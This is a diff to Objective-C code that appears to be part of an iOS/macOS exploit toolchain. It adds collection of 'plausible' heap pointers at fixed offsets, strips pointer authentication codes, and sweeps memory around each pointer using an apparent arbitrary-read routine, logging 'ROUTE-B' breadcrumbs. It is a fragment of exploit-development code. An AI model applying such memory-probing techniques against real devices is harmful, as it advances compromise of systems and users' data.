@@ -1309,6 +1309,23 @@ static NSUInteger gRouteBRecVal5N = 0;
 // window array's field-4 objects, NEVER swept).
 static uint64_t gRouteBRecVal6[32];
 static NSUInteger gRouteBRecVal6N = 0;
+// beta153: the win+0xb78/+0x1008/+0x1030/+0x1058... +8 objects (the
+// 0xfe0037/0xfe0055 band -- the window array's +8 field objects, NEVER
+// swept; the win-band collector filtered them as "win neighbourhood"?
+// No -- they're 0xfe0037, plausible, but the collector only sees the
+// chase TARGETS which skip win-band pointers... actually 0xfe0037 is
+// NOT in the window (win=0xfe004e743000). They WERE targets. But the
+// chase loop only vtable-checks +0. Collect them here.)
+static uint64_t gRouteBRecVal7[32];
+static NSUInteger gRouteBRecVal7N = 0;
+static void RouteBCollectRecVal7(uint64_t v) {
+    if (!RouteBPointerPlausible(v)) return;
+    uint64_t band = (v >> 32) & 0xffff;
+    if (band < 0xfd00 || band > 0xfeff) return;
+    for (NSUInteger i = 0; i < gRouteBRecVal7N; i += 1)
+        if (gRouteBRecVal7[i] == v) return;
+    if (gRouteBRecVal7N < 32) gRouteBRecVal7[gRouteBRecVal7N++] = v;
+}
 static void RouteBCollectRecVal6(uint64_t v) {
     uint64_t c = RouteBStripPAC(v);
     if (!RouteBPointerPlausible(c)) return;
@@ -2331,6 +2348,11 @@ typedef struct {
             // beta152: the field-4 objects (0x1020, 0x1048, 0x1070, ...).
             if (off >= 0x1020 && off <= 0x1520 && ((off - 0x1020) % 0x28) == 0)
                 RouteBCollectRecVal6(word);
+            // beta153: the +8 objects (0xb78, 0x1008, 0x1030, 0x1058, ...
+            // -- the 0xfe0037/0xfe0055 band).
+            if ((off == 0xb78 || (off >= 0x1008 && off <= 0x1538 &&
+                ((off - 0x1008) % 0x28) == 0)))
+                RouteBCollectRecVal7(word);
             uint64_t t = RouteBStripPAC(word);
             if (!RouteBPointerPlausible(t)) continue;
             // Skip pointers landing back in the image (window neighbourhood).
@@ -3350,6 +3372,15 @@ typedef struct {
                 zweep("rec6", gRouteBRecVal6[vi], 0x200);
             [self routeBCrumb:[NSString stringWithFormat:
                 @"ROUTE-B %@ REC6SWEEP done", tag]];
+            // beta153: the win+0xb78/+0x1008/+0x1030... +8 objects (the
+            // 0xfe0037/0xfe0055 band). Sweep each +/-0x200.
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ REC7SWEEP start n=%lu", tag,
+                (unsigned long)gRouteBRecVal7N]];
+            for (NSUInteger vi = 0; vi < gRouteBRecVal7N; vi += 1)
+                zweep("rec7", gRouteBRecVal7[vi], 0x200);
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ REC7SWEEP done", tag]];
             // beta145: the 0xfe2513 window band (the program-load heap per
             // the kext trace). Sweep the first 16 distinct objects, each
             // +/-0x100 (256 reads each = 4k total).
